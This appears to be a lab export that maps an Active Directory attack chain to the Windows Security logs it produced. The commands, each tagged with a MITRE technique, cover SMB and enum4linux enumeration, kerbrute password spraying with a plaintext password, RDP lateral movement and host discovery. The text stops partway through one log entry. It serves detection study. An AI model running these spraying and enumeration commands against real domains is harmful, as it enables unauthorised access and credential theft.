@@ -1,0 +1,2116 @@
+WEEK 8 ATTACK CHAIN - MAPPED RAW LOG EXPORT
+Summary:
+- CSV rows processed: 67
+- Unique RecordNumbers found: 38
+- Expected mapped RecordNumbers: 38
+- Missing expected RecordNumbers: None
+- Extra RecordNumbers not in mapping: None
+- Commands marked not logged/skipped: 1, 2, 5, 20, 21, 22, 23, 25, 26, 29, 31, 32, 33, 40, 41
+
+====================================================================================================
+
+SR NO. "3"
+COMMAND: "smbclient -L //10.10.10.10 -N"
+MITRE PHASE/TECHNIQUE: "Discovery / T1135 Network Share Discovery"
+RECORD NUMBER: "305681"
+SPLUNK METADATA: time="2026-04-18 19:17:00.619 AEST" host="DC1" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/18/2026 02:17:00.619 AM
+LogName=Security
+EventCode=4624
+EventType=0
+ComputerName=DC1.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=305681
+Keywords=Audit Success
+TaskCategory=Logon
+OpCode=Info
+Message=An account was successfully logged on.
+
+Subject:
+	Security ID:		S-1-0-0
+	Account Name:		-
+	Account Domain:		-
+	Logon ID:		0x0
+
+Logon Information:
+	Logon Type:		3
+	Restricted Admin Mode:	-
+	Virtual Account:		No
+	Elevated Token:		No
+
+Impersonation Level:		Impersonation
+
+New Logon:
+	Security ID:		S-1-5-7
+	Account Name:		ANONYMOUS LOGON
+	Account Domain:		NT AUTHORITY
+	Logon ID:		0x3068C45
+	Linked Logon ID:		0x0
+	Network Account Name:	-
+	Network Account Domain:	-
+	Logon GUID:		{00000000-0000-0000-0000-000000000000}
+
+Process Information:
+	Process ID:		0x0
+	Process Name:		-
+
+Network Information:
+	Workstation Name:	-
+	Source Network Address:	10.10.10.30
+	Source Port:		53344
+
+Detailed Authentication Information:
+	Logon Process:		NtLmSsp 
+	Authentication Package:	NTLM
+	Transited Services:	-
+	Package Name (NTLM only):	NTLM V1
+	Key Length:		128
+
+This event is generated when a logon session is created. It is generated on the computer that was accessed.
+
+The subject fields indicate the account on the local system which requested the logon. This is most commonly a service such as the Server service, or a local process such as Winlogon.exe or Services.exe.
+
+The logon type field indicates the kind of logon that occurred. The most common types are 2 (interactive) and 3 (network).
+
+The New Logon fields indicate the account for whom the new logon was created, i.e. the account that was logged on.
+
+The network fields indicate where a remote logon request originated. Workstation name is not always available and may be left blank in some cases.
+
+The impersonation level field indicates the extent to which a process in the logon session can impersonate.
+
+The authentication information fields provide detailed information about this specific logon request.
+	- Logon GUID is a unique identifier that can be used to correlate this event with a KDC event.
+	- Transited services indicate which intermediate services have participated in this logon request.
+	- Package name indicates which sub-protocol was used among the NTLM protocols.
+	- Key length indicates the length of the generated session key. This will be 0 if no session key was requested.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "4"
+COMMAND: "enum4linux -a 10.10.10.10"
+MITRE PHASE/TECHNIQUE: "Discovery / T1087 Account Discovery + T1018 Remote System Discovery"
+RECORD NUMBER: "305863"
+SPLUNK METADATA: time="2026-04-18 19:26:21.098 AEST" host="DC1" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/18/2026 02:26:21.098 AM
+LogName=Security
+EventCode=4624
+EventType=0
+ComputerName=DC1.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=305863
+Keywords=Audit Success
+TaskCategory=Logon
+OpCode=Info
+Message=An account was successfully logged on.
+
+Subject:
+	Security ID:		S-1-0-0
+	Account Name:		-
+	Account Domain:		-
+	Logon ID:		0x0
+
+Logon Information:
+	Logon Type:		3
+	Restricted Admin Mode:	-
+	Virtual Account:		No
+	Elevated Token:		No
+
+Impersonation Level:		Impersonation
+
+New Logon:
+	Security ID:		S-1-5-7
+	Account Name:		ANONYMOUS LOGON
+	Account Domain:		ADITYACORP
+	Logon ID:		0x30A964E
+	Linked Logon ID:		0x0
+	Network Account Name:	-
+	Network Account Domain:	-
+	Logon GUID:		{00000000-0000-0000-0000-000000000000}
+
+Process Information:
+	Process ID:		0x0
+	Process Name:		-
+
+Network Information:
+	Workstation Name:	KALI
+	Source Network Address:	10.10.10.30
+	Source Port:		52846
+
+Detailed Authentication Information:
+	Logon Process:		NtLmSsp 
+	Authentication Package:	NTLM
+	Transited Services:	-
+	Package Name (NTLM only):	NTLM V1
+	Key Length:		128
+
+This event is generated when a logon session is created. It is generated on the computer that was accessed.
+
+The subject fields indicate the account on the local system which requested the logon. This is most commonly a service such as the Server service, or a local process such as Winlogon.exe or Services.exe.
+
+The logon type field indicates the kind of logon that occurred. The most common types are 2 (interactive) and 3 (network).
+
+The New Logon fields indicate the account for whom the new logon was created, i.e. the account that was logged on.
+
+The network fields indicate where a remote logon request originated. Workstation name is not always available and may be left blank in some cases.
+
+The impersonation level field indicates the extent to which a process in the logon session can impersonate.
+
+The authentication information fields provide detailed information about this specific logon request.
+	- Logon GUID is a unique identifier that can be used to correlate this event with a KDC event.
+	- Transited services indicate which intermediate services have participated in this logon request.
+	- Package name indicates which sub-protocol was used among the NTLM protocols.
+	- Key length indicates the length of the generated session key. This will be 0 if no session key was requested.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "6"
+COMMAND: "kerbrute passwordspray -d adityacorp.local --dc 10.10.10.10 users.txt <common-password> --delay 500"
+MITRE PHASE/TECHNIQUE: "Credential Access / T1110.003 Password Spraying"
+RECORD NUMBER: "307453"
+SPLUNK METADATA: time="2026-04-18 20:51:44.661 AEST" host="DC1" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/18/2026 08:51:44.661 PM
+LogName=Security
+EventCode=4771
+EventType=0
+ComputerName=DC1.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=307453
+Keywords=Audit Failure
+TaskCategory=Kerberos Authentication Service
+OpCode=Info
+Message=Kerberos pre-authentication failed.
+
+Account Information:
+	Security ID:		S-1-5-21-837243698-722117032-4204699626-500
+	Account Name:		Administrator
+
+Service Information:
+	Service Name:		krbtgt/ADITYACORP.LOCAL
+
+Network Information:
+	Client Address:		10.10.10.30
+	Client Port:		45579
+
+Additional Information:
+	Ticket Options:		0x10
+	Failure Code:		0x18
+	Pre-Authentication Type:	2
+
+Certificate Information:
+	Certificate Issuer Name:		
+	Certificate Serial Number: 	
+	Certificate Thumbprint:		
+
+Certificate information is only provided if a certificate was used for pre-authentication.
+
+Pre-authentication types, ticket options and failure codes are defined in RFC 4120.
+
+If the ticket was malformed or damaged during transit and could not be decrypted, then many fields in this event might not be present.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "6"
+COMMAND: "kerbrute passwordspray -d adityacorp.local --dc 10.10.10.10 users.txt <common-password> --delay 500"
+MITRE PHASE/TECHNIQUE: "Credential Access / T1110.003 Password Spraying"
+RECORD NUMBER: "307456"
+SPLUNK METADATA: time="2026-04-18 20:51:46.659 AEST" host="DC1" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/18/2026 08:51:46.659 PM
+LogName=Security
+EventCode=4771
+EventType=0
+ComputerName=DC1.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=307456
+Keywords=Audit Failure
+TaskCategory=Kerberos Authentication Service
+OpCode=Info
+Message=Kerberos pre-authentication failed.
+
+Account Information:
+	Security ID:		S-1-5-21-837243698-722117032-4204699626-1107
+	Account Name:		ITAdmin
+
+Service Information:
+	Service Name:		krbtgt/ADITYACORP.LOCAL
+
+Network Information:
+	Client Address:		10.10.10.30
+	Client Port:		42201
+
+Additional Information:
+	Ticket Options:		0x10
+	Failure Code:		0x18
+	Pre-Authentication Type:	2
+
+Certificate Information:
+	Certificate Issuer Name:		
+	Certificate Serial Number: 	
+	Certificate Thumbprint:		
+
+Certificate information is only provided if a certificate was used for pre-authentication.
+
+Pre-authentication types, ticket options and failure codes are defined in RFC 4120.
+
+If the ticket was malformed or damaged during transit and could not be decrypted, then many fields in this event might not be present.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "6"
+COMMAND: "kerbrute passwordspray -d adityacorp.local --dc 10.10.10.10 users.txt <common-password> --delay 500"
+MITRE PHASE/TECHNIQUE: "Credential Access / T1110.003 Password Spraying"
+RECORD NUMBER: "307458"
+SPLUNK METADATA: time="2026-04-18 20:51:49.670 AEST" host="DC1" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/18/2026 08:51:49.670 PM
+LogName=Security
+EventCode=4771
+EventType=0
+ComputerName=DC1.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=307458
+Keywords=Audit Failure
+TaskCategory=Kerberos Authentication Service
+OpCode=Info
+Message=Kerberos pre-authentication failed.
+
+Account Information:
+	Security ID:		S-1-5-21-837243698-722117032-4204699626-1104
+	Account Name:		User1
+
+Service Information:
+	Service Name:		krbtgt/ADITYACORP.LOCAL
+
+Network Information:
+	Client Address:		10.10.10.30
+	Client Port:		42056
+
+Additional Information:
+	Ticket Options:		0x10
+	Failure Code:		0x18
+	Pre-Authentication Type:	2
+
+Certificate Information:
+	Certificate Issuer Name:		
+	Certificate Serial Number: 	
+	Certificate Thumbprint:		
+
+Certificate information is only provided if a certificate was used for pre-authentication.
+
+Pre-authentication types, ticket options and failure codes are defined in RFC 4120.
+
+If the ticket was malformed or damaged during transit and could not be decrypted, then many fields in this event might not be present.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "6"
+COMMAND: "kerbrute passwordspray -d adityacorp.local --dc 10.10.10.10 users.txt <common-password> --delay 500"
+MITRE PHASE/TECHNIQUE: "Credential Access / T1110.003 Password Spraying"
+RECORD NUMBER: "307459"
+SPLUNK METADATA: time="2026-04-18 20:51:50.164 AEST" host="DC1" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/18/2026 08:51:50.164 PM
+LogName=Security
+EventCode=4771
+EventType=0
+ComputerName=DC1.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=307459
+Keywords=Audit Failure
+TaskCategory=Kerberos Authentication Service
+OpCode=Info
+Message=Kerberos pre-authentication failed.
+
+Account Information:
+	Security ID:		S-1-5-21-837243698-722117032-4204699626-1105
+	Account Name:		User2
+
+Service Information:
+	Service Name:		krbtgt/ADITYACORP.LOCAL
+
+Network Information:
+	Client Address:		10.10.10.30
+	Client Port:		39277
+
+Additional Information:
+	Ticket Options:		0x10
+	Failure Code:		0x18
+	Pre-Authentication Type:	2
+
+Certificate Information:
+	Certificate Issuer Name:		
+	Certificate Serial Number: 	
+	Certificate Thumbprint:		
+
+Certificate information is only provided if a certificate was used for pre-authentication.
+
+Pre-authentication types, ticket options and failure codes are defined in RFC 4120.
+
+If the ticket was malformed or damaged during transit and could not be decrypted, then many fields in this event might not be present.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "6"
+COMMAND: "kerbrute passwordspray -d adityacorp.local --dc 10.10.10.10 users.txt <common-password> --delay 500"
+MITRE PHASE/TECHNIQUE: "Credential Access / T1110.003 Password Spraying"
+RECORD NUMBER: "307461"
+SPLUNK METADATA: time="2026-04-18 20:51:50.673 AEST" host="DC1" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/18/2026 08:51:50.673 PM
+LogName=Security
+EventCode=4771
+EventType=0
+ComputerName=DC1.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=307461
+Keywords=Audit Failure
+TaskCategory=Kerberos Authentication Service
+OpCode=Info
+Message=Kerberos pre-authentication failed.
+
+Account Information:
+	Security ID:		S-1-5-21-837243698-722117032-4204699626-1106
+	Account Name:		User3
+
+Service Information:
+	Service Name:		krbtgt/ADITYACORP.LOCAL
+
+Network Information:
+	Client Address:		10.10.10.30
+	Client Port:		44239
+
+Additional Information:
+	Ticket Options:		0x10
+	Failure Code:		0x18
+	Pre-Authentication Type:	2
+
+Certificate Information:
+	Certificate Issuer Name:		
+	Certificate Serial Number: 	
+	Certificate Thumbprint:		
+
+Certificate information is only provided if a certificate was used for pre-authentication.
+
+Pre-authentication types, ticket options and failure codes are defined in RFC 4120.
+
+If the ticket was malformed or damaged during transit and could not be decrypted, then many fields in this event might not be present.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "7"
+COMMAND: "kerbrute passwordspray -d adityacorp.local --dc 10.10.10.10 users.txt '#U$er1aditya' --delay 500"
+MITRE PHASE/TECHNIQUE: "Credential Access / T1110.003 Password Spraying"
+RECORD NUMBER: "307852"
+SPLUNK METADATA: time="2026-04-18 21:13:36.354 AEST" host="DC1" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/18/2026 09:13:36.354 PM
+LogName=Security
+EventCode=4771
+EventType=0
+ComputerName=DC1.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=307852
+Keywords=Audit Failure
+TaskCategory=Kerberos Authentication Service
+OpCode=Info
+Message=Kerberos pre-authentication failed.
+
+Account Information:
+	Security ID:		S-1-5-21-837243698-722117032-4204699626-500
+	Account Name:		Administrator
+
+Service Information:
+	Service Name:		krbtgt/ADITYACORP.LOCAL
+
+Network Information:
+	Client Address:		10.10.10.30
+	Client Port:		38140
+
+Additional Information:
+	Ticket Options:		0x10
+	Failure Code:		0x18
+	Pre-Authentication Type:	2
+
+Certificate Information:
+	Certificate Issuer Name:		
+	Certificate Serial Number: 	
+	Certificate Thumbprint:		
+
+Certificate information is only provided if a certificate was used for pre-authentication.
+
+Pre-authentication types, ticket options and failure codes are defined in RFC 4120.
+
+If the ticket was malformed or damaged during transit and could not be decrypted, then many fields in this event might not be present.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "7"
+COMMAND: "kerbrute passwordspray -d adityacorp.local --dc 10.10.10.10 users.txt '#U$er1aditya' --delay 500"
+MITRE PHASE/TECHNIQUE: "Credential Access / T1110.003 Password Spraying"
+RECORD NUMBER: "307855"
+SPLUNK METADATA: time="2026-04-18 21:13:38.359 AEST" host="DC1" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/18/2026 09:13:38.359 PM
+LogName=Security
+EventCode=4771
+EventType=0
+ComputerName=DC1.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=307855
+Keywords=Audit Failure
+TaskCategory=Kerberos Authentication Service
+OpCode=Info
+Message=Kerberos pre-authentication failed.
+
+Account Information:
+	Security ID:		S-1-5-21-837243698-722117032-4204699626-1107
+	Account Name:		ITAdmin
+
+Service Information:
+	Service Name:		krbtgt/ADITYACORP.LOCAL
+
+Network Information:
+	Client Address:		10.10.10.30
+	Client Port:		46725
+
+Additional Information:
+	Ticket Options:		0x10
+	Failure Code:		0x18
+	Pre-Authentication Type:	2
+
+Certificate Information:
+	Certificate Issuer Name:		
+	Certificate Serial Number: 	
+	Certificate Thumbprint:		
+
+Certificate information is only provided if a certificate was used for pre-authentication.
+
+Pre-authentication types, ticket options and failure codes are defined in RFC 4120.
+
+If the ticket was malformed or damaged during transit and could not be decrypted, then many fields in this event might not be present.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "7"
+COMMAND: "kerbrute passwordspray -d adityacorp.local --dc 10.10.10.10 users.txt '#U$er1aditya' --delay 500"
+MITRE PHASE/TECHNIQUE: "Credential Access / T1110.003 Password Spraying"
+RECORD NUMBER: "307858"
+SPLUNK METADATA: time="2026-04-18 21:13:41.377 AEST" host="DC1" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/18/2026 09:13:41.377 PM
+LogName=Security
+EventCode=4768
+EventType=0
+ComputerName=DC1.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=307858
+Keywords=Audit Success
+TaskCategory=Kerberos Authentication Service
+OpCode=Info
+Message=A Kerberos authentication ticket (TGT) was requested.
+
+Account Information:
+	Account Name:		User1
+	Supplied Realm Name:	ADITYACORP.LOCAL
+	User ID:			S-1-5-21-837243698-722117032-4204699626-1104
+
+Service Information:
+	Service Name:		krbtgt
+	Service ID:		S-1-5-21-837243698-722117032-4204699626-502
+
+Network Information:
+	Client Address:		::ffff:10.10.10.30
+	Client Port:		45420
+
+Additional Information:
+	Ticket Options:		0x10
+	Result Code:		0x0
+	Ticket Encryption Type:	0x12
+	Pre-Authentication Type:	2
+
+Certificate Information:
+	Certificate Issuer Name:		
+	Certificate Serial Number:	
+	Certificate Thumbprint:		
+
+Certificate information is only provided if a certificate was used for pre-authentication.
+
+Pre-authentication types, ticket options, encryption types and result codes are defined in RFC 4120.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "7"
+COMMAND: "kerbrute passwordspray -d adityacorp.local --dc 10.10.10.10 users.txt '#U$er1aditya' --delay 500"
+MITRE PHASE/TECHNIQUE: "Credential Access / T1110.003 Password Spraying"
+RECORD NUMBER: "307862"
+SPLUNK METADATA: time="2026-04-18 21:13:41.862 AEST" host="DC1" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/18/2026 09:13:41.862 PM
+LogName=Security
+EventCode=4771
+EventType=0
+ComputerName=DC1.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=307862
+Keywords=Audit Failure
+TaskCategory=Kerberos Authentication Service
+OpCode=Info
+Message=Kerberos pre-authentication failed.
+
+Account Information:
+	Security ID:		S-1-5-21-837243698-722117032-4204699626-1105
+	Account Name:		User2
+
+Service Information:
+	Service Name:		krbtgt/ADITYACORP.LOCAL
+
+Network Information:
+	Client Address:		10.10.10.30
+	Client Port:		36628
+
+Additional Information:
+	Ticket Options:		0x10
+	Failure Code:		0x18
+	Pre-Authentication Type:	2
+
+Certificate Information:
+	Certificate Issuer Name:		
+	Certificate Serial Number: 	
+	Certificate Thumbprint:		
+
+Certificate information is only provided if a certificate was used for pre-authentication.
+
+Pre-authentication types, ticket options and failure codes are defined in RFC 4120.
+
+If the ticket was malformed or damaged during transit and could not be decrypted, then many fields in this event might not be present.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "7"
+COMMAND: "kerbrute passwordspray -d adityacorp.local --dc 10.10.10.10 users.txt '#U$er1aditya' --delay 500"
+MITRE PHASE/TECHNIQUE: "Credential Access / T1110.003 Password Spraying"
+RECORD NUMBER: "307863"
+SPLUNK METADATA: time="2026-04-18 21:13:42.367 AEST" host="DC1" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/18/2026 09:13:42.367 PM
+LogName=Security
+EventCode=4771
+EventType=0
+ComputerName=DC1.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=307863
+Keywords=Audit Failure
+TaskCategory=Kerberos Authentication Service
+OpCode=Info
+Message=Kerberos pre-authentication failed.
+
+Account Information:
+	Security ID:		S-1-5-21-837243698-722117032-4204699626-1106
+	Account Name:		User3
+
+Service Information:
+	Service Name:		krbtgt/ADITYACORP.LOCAL
+
+Network Information:
+	Client Address:		10.10.10.30
+	Client Port:		45165
+
+Additional Information:
+	Ticket Options:		0x10
+	Failure Code:		0x18
+	Pre-Authentication Type:	2
+
+Certificate Information:
+	Certificate Issuer Name:		
+	Certificate Serial Number: 	
+	Certificate Thumbprint:		
+
+Certificate information is only provided if a certificate was used for pre-authentication.
+
+Pre-authentication types, ticket options and failure codes are defined in RFC 4120.
+
+If the ticket was malformed or damaged during transit and could not be decrypted, then many fields in this event might not be present.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "8"
+COMMAND: "xfreerdp /u:User1 /p:'#U$er1aditya' /d:adityacorp.local /v:10.10.10.20"
+MITRE PHASE/TECHNIQUE: "Lateral Movement / T1021.001 Remote Services: RDP"
+RECORD NUMBER: "221463"
+SPLUNK METADATA: time="2026-04-18 21:42:33.412 AEST" host="EMP01" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/18/2026 09:42:33.412 PM
+LogName=Security
+EventCode=4624
+EventType=0
+ComputerName=EMP01.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=221463
+Keywords=Audit Success
+TaskCategory=Logon
+OpCode=Info
+Message=An account was successfully logged on.
+
+Subject:
+	Security ID:		S-1-5-18
+	Account Name:		EMP01$
+	Account Domain:		ADITYACORP
+	Logon ID:		0x3E7
+
+Logon Information:
+	Logon Type:		10
+	Restricted Admin Mode:	No
+	Virtual Account:		No
+	Elevated Token:		No
+
+Impersonation Level:		Impersonation
+
+New Logon:
+	Security ID:		S-1-5-21-837243698-722117032-4204699626-1104
+	Account Name:		User1
+	Account Domain:		ADITYACORP
+	Logon ID:		0x2E3CD59
+	Linked Logon ID:		0x0
+	Network Account Name:	-
+	Network Account Domain:	-
+	Logon GUID:		{48aa69eb-fa04-42ee-c2d4-5c8912c857de}
+
+Process Information:
+	Process ID:		0x43c
+	Process Name:		C:\Windows\System32\svchost.exe
+
+Network Information:
+	Workstation Name:	EMP01
+	Source Network Address:	10.10.10.30
+	Source Port:		0
+
+Detailed Authentication Information:
+	Logon Process:		User32 
+	Authentication Package:	Negotiate
+	Transited Services:	-
+	Package Name (NTLM only):	-
+	Key Length:		0
+
+This event is generated when a logon session is created. It is generated on the computer that was accessed.
+
+The subject fields indicate the account on the local system which requested the logon. This is most commonly a service such as the Server service, or a local process such as Winlogon.exe or Services.exe.
+
+The logon type field indicates the kind of logon that occurred. The most common types are 2 (interactive) and 3 (network).
+
+The New Logon fields indicate the account for whom the new logon was created, i.e. the account that was logged on.
+
+The network fields indicate where a remote logon request originated. Workstation name is not always available and may be left blank in some cases.
+
+The impersonation level field indicates the extent to which a process in the logon session can impersonate.
+
+The authentication information fields provide detailed information about this specific logon request.
+	- Logon GUID is a unique identifier that can be used to correlate this event with a KDC event.
+	- Transited services indicate which intermediate services have participated in this logon request.
+	- Package name indicates which sub-protocol was used among the NTLM protocols.
+	- Key length indicates the length of the generated session key. This will be 0 if no session key was requested.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "9"
+COMMAND: "cmd.exe"
+MITRE PHASE/TECHNIQUE: "Execution / T1059.003 Windows Command Shell"
+RECORD NUMBER: "221577"
+SPLUNK METADATA: time="2026-04-18 21:51:18.070 AEST" host="EMP01" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/18/2026 09:51:18.070 PM
+LogName=Security
+EventCode=4688
+EventType=0
+ComputerName=EMP01.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=221577
+Keywords=Audit Success
+TaskCategory=Process Creation
+OpCode=Info
+Message=A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-21-837243698-722117032-4204699626-1104
+	Account Name:		User1
+	Account Domain:		ADITYACORP
+	Logon ID:		0x44C9BA
+
+Target Subject:
+	Security ID:		S-1-0-0
+	Account Name:		-
+	Account Domain:		-
+	Logon ID:		0x0
+
+Process Information:
+	New Process ID:		0xb7c
+	New Process Name:	C:\Windows\System32\cmd.exe
+	Token Elevation Type:	%%1936
+	Mandatory Label:		S-1-16-8192
+	Creator Process ID:	0x1030
+	Creator Process Name:	C:\Windows\explorer.exe
+	Process Command Line:	"C:\Windows\system32\cmd.exe" 
+
+Token Elevation Type indicates the type of token that was assigned to the new process in accordance with User Account Control policy.
+
+Type 1 is a full token with no privileges removed or groups disabled.  A full token is only used if User Account Control is disabled or if the user is the built-in Administrator account or a service account.
+
+Type 2 is an elevated token with no privileges removed or groups disabled.  An elevated token is used when User Account Control is enabled and the user chooses to start the program using Run as administrator.  An elevated token is also used when an application is configured to always require administrative privilege or to always require maximum privilege, and the user is a member of the Administrators group.
+
+Type 3 is a limited token with administrative privileges removed and administrative groups disabled.  The limited token is used when User Account Control is enabled, the application does not require administrative privilege, and the user does not choose to start the program using Run as administrator.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "10"
+COMMAND: "whoami"
+MITRE PHASE/TECHNIQUE: "Discovery / T1033 System Owner/User Discovery"
+RECORD NUMBER: "221585"
+SPLUNK METADATA: time="2026-04-18 21:51:30.472 AEST" host="EMP01" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/18/2026 09:51:30.472 PM
+LogName=Security
+EventCode=4688
+EventType=0
+ComputerName=EMP01.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=221585
+Keywords=Audit Success
+TaskCategory=Process Creation
+OpCode=Info
+Message=A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-21-837243698-722117032-4204699626-1104
+	Account Name:		User1
+	Account Domain:		ADITYACORP
+	Logon ID:		0x44C9BA
+
+Target Subject:
+	Security ID:		S-1-0-0
+	Account Name:		-
+	Account Domain:		-
+	Logon ID:		0x0
+
+Process Information:
+	New Process ID:		0x2390
+	New Process Name:	C:\Windows\System32\whoami.exe
+	Token Elevation Type:	%%1936
+	Mandatory Label:		S-1-16-8192
+	Creator Process ID:	0xb7c
+	Creator Process Name:	C:\Windows\System32\cmd.exe
+	Process Command Line:	whoami
+
+Token Elevation Type indicates the type of token that was assigned to the new process in accordance with User Account Control policy.
+
+Type 1 is a full token with no privileges removed or groups disabled.  A full token is only used if User Account Control is disabled or if the user is the built-in Administrator account or a service account.
+
+Type 2 is an elevated token with no privileges removed or groups disabled.  An elevated token is used when User Account Control is enabled and the user chooses to start the program using Run as administrator.  An elevated token is also used when an application is configured to always require administrative privilege or to always require maximum privilege, and the user is a member of the Administrators group.
+
+Type 3 is a limited token with administrative privileges removed and administrative groups disabled.  The limited token is used when User Account Control is enabled, the application does not require administrative privilege, and the user does not choose to start the program using Run as administrator.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "11"
+COMMAND: "whoami /groups"
+MITRE PHASE/TECHNIQUE: "Discovery / T1069 Permission Groups Discovery"
+RECORD NUMBER: "221586"
+SPLUNK METADATA: time="2026-04-18 21:51:39.675 AEST" host="EMP01" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/18/2026 09:51:39.675 PM
+LogName=Security
+EventCode=4688
+EventType=0
+ComputerName=EMP01.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=221586
+Keywords=Audit Success
+TaskCategory=Process Creation
+OpCode=Info
+Message=A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-21-837243698-722117032-4204699626-1104
+	Account Name:		User1
+	Account Domain:		ADITYACORP
+	Logon ID:		0x44C9BA
+
+Target Subject:
+	Security ID:		S-1-0-0
+	Account Name:		-
+	Account Domain:		-
+	Logon ID:		0x0
+
+Process Information:
+	New Process ID:		0x1124
+	New Process Name:	C:\Windows\System32\whoami.exe
+	Token Elevation Type:	%%1936
+	Mandatory Label:		S-1-16-8192
+	Creator Process ID:	0xb7c
+	Creator Process Name:	C:\Windows\System32\cmd.exe
+	Process Command Line:	whoami  /groups
+
+Token Elevation Type indicates the type of token that was assigned to the new process in accordance with User Account Control policy.
+
+Type 1 is a full token with no privileges removed or groups disabled.  A full token is only used if User Account Control is disabled or if the user is the built-in Administrator account or a service account.
+
+Type 2 is an elevated token with no privileges removed or groups disabled.  An elevated token is used when User Account Control is enabled and the user chooses to start the program using Run as administrator.  An elevated token is also used when an application is configured to always require administrative privilege or to always require maximum privilege, and the user is a member of the Administrators group.
+
+Type 3 is a limited token with administrative privileges removed and administrative groups disabled.  The limited token is used when User Account Control is enabled, the application does not require administrative privilege, and the user does not choose to start the program using Run as administrator.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "12"
+COMMAND: "systeminfo"
+MITRE PHASE/TECHNIQUE: "Discovery / T1082 System Information Discovery"
+RECORD NUMBER: "221587"
+SPLUNK METADATA: time="2026-04-18 21:51:49.408 AEST" host="EMP01" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/18/2026 09:51:49.408 PM
+LogName=Security
+EventCode=4688
+EventType=0
+ComputerName=EMP01.adityacorp.local
+SourceName=Microsoft Windows security auditing.
+Type=Information
+RecordNumber=221587
+Keywords=Audit Success
+TaskCategory=Process Creation
+OpCode=Info
+Message=A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-21-837243698-722117032-4204699626-1104
+	Account Name:		User1
+	Account Domain:		ADITYACORP
+	Logon ID:		0x44C9BA
+
+Target Subject:
+	Security ID:		S-1-0-0
+	Account Name:		-
+	Account Domain:		-
+	Logon ID:		0x0
+
+Process Information:
+	New Process ID:		0x195c
+	New Process Name:	C:\Windows\System32\systeminfo.exe
+	Token Elevation Type:	%%1936
+	Mandatory Label:		S-1-16-8192
+	Creator Process ID:	0xb7c
+	Creator Process Name:	C:\Windows\System32\cmd.exe
+	Process Command Line:	systeminfo
+
+Token Elevation Type indicates the type of token that was assigned to the new process in accordance with User Account Control policy.
+
+Type 1 is a full token with no privileges removed or groups disabled.  A full token is only used if User Account Control is disabled or if the user is the built-in Administrator account or a service account.
+
+Type 2 is an elevated token with no privileges removed or groups disabled.  An elevated token is used when User Account Control is enabled and the user chooses to start the program using Run as administrator.  An elevated token is also used when an application is configured to always require administrative privilege or to always require maximum privilege, and the user is a member of the Administrators group.
+
+Type 3 is a limited token with administrative privileges removed and administrative groups disabled.  The limited token is used when User Account Control is enabled, the application does not require administrative privilege, and the user does not choose to start the program using Run as administrator.
+
+----------------------------------------------------------------------------------------------------
+
+SR NO. "13"
+COMMAND: "hostname"
+MITRE PHASE/TECHNIQUE: "Discovery / T1082 System Information Discovery"
+RECORD NUMBER: "221601"
+SPLUNK METADATA: time="2026-04-18 21:52:27.074 AEST" host="EMP01" source="WinEventLog:Security" sourcetype="WinEventLog:Security"
+LOG:
+04/18/2026 09:52:27.074 PM
+LogName=Security
+EventCode=4688
+EventType=0
